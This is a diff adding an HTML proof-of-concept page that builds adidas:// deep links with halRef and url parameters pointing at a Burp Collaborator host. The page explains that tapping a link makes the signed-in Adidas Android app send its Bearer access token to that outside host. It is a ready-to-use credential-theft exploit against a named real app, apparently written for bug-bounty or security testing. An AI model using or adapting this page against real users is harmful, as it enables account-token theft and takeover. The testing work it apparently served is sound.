@@ -1,0 +1,83 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>com.adidas.app deeplink / Burp Collaborator</title>
+<style>
+  body { font: 18px/1.5 system-ui, sans-serif; margin: 24px; max-width: 720px; }
+  label { display: block; margin: 20px 0 6px; font-weight: 700; }
+  input { width: 100%; box-sizing: border-box; padding: 12px; font: inherit; }
+  a.button { display: block; margin: 16px 0; padding: 18px; background: #000; color: #fff; text-decoration: none; border-radius: 6px; }
+  code { word-break: break-all; background: #eee; padding: 2px 4px; }
+  .note { color: #444; }
+</style>
+</head>
+<body>
+<h1>com.adidas.app deeplink to Burp Collaborator</h1>
+
+<p class="note">Host this page over HTTPS. Paste the Burp Collaborator host below (the hostname only, for example <code>abc123.oastify.com</code>), or open this page with <code>?host=abc123.oastify.com</code>.</p>
+
+<label for="host">Burp Collaborator host</label>
+<input id="host" autocomplete="off" spellcheck="false" placeholder="abc123.oastify.com">
+
+<a id="link-rel" class="button" href="#">A. Open com.adidas.app (halRef //host)</a>
+<a id="link-abs" class="button" href="#">B. Open com.adidas.app (halRef https://host)</a>
+<a id="link-latte" class="button" href="#">C. Open content page route (needs in-app action)</a>
+
+<p class="note">The primary link is <strong>A</strong>. It uses the verified scheme-relative <code>halRef</code> form. On an Android device with the signed-in <code>com.adidas.app</code> installed, open this page in Chrome and tap A. The app should issue <code>GET https://&lt;collaborator-host&gt;/adidas-f6-rel</code> with <code>Authorization: Bearer &lt;access token&gt;</code>. Poll Burp Collaborator after the tap.</p>
+
+<p class="note">B uses an absolute <code>https://</code> <code>halRef</code>. C uses the secondary <code>content/pages</code> route and requires tapping the rendered in-app action to send the token-bearing request.</p>
+
+<p class="note">Generated targets:</p>
+<p><code id="show-rel"></code></p>
+<p><code id="show-abs"></code></p>
+<p><code id="show-latte"></code></p>
+
+<script>
+(function () {
+  var input = document.getElementById('host');
+  var linkRel = document.getElementById('link-rel');
+  var linkAbs = document.getElementById('link-abs');
+  var linkLatte = document.getElementById('link-latte');
+  var showRel = document.getElementById('show-rel');
+  var showAbs = document.getElementById('show-abs');
+  var showLatte = document.getElementById('show-latte');
+
+  function normalizeHost(value) {
+    value = (value || '').trim();
+    value = value.replace(/^[a-z][a-z0-9+.-]*:\/\//i, '');
+    value = value.split('/')[0];
+    return value;
+  }
+
+  function update() {
+    var host = normalizeHost(input.value);
+    if (!host) {
+      linkRel.href = '#';
+      linkAbs.href = '#';
+      linkLatte.href = '#';
+      showRel.textContent = 'adidas://linked-products?halRef=//<collaborator-host>/adidas-f6-rel';
+      showAbs.textContent = 'adidas://linked-products?halRef=https://<collaborator-host>/adidas-f6-abs';
+      showLatte.textContent = 'adidas://content/pages?url=//<collaborator-host>/adidas-f6-latte';
+      return;
+    }
+    var rel = 'adidas://linked-products?halRef=//' + host + '/adidas-f6-rel';
+    var abs = 'adidas://linked-products?halRef=https://' + host + '/adidas-f6-abs';
+    var latte = 'adidas://content/pages?url=//' + host + '/adidas-f6-latte';
+    linkRel.href = rel;
+    linkAbs.href = abs;
+    linkLatte.href = latte;
+    showRel.textContent = rel;
+    showAbs.textContent = abs;
+    showLatte.textContent = latte;
+  }
+
+  var params = new URLSearchParams(window.location.search);
+  if (params.get('host')) input.value = params.get('host');
+  input.addEventListener('input', update);
+  update();
+})();
+</script>
+</body>
+</html>
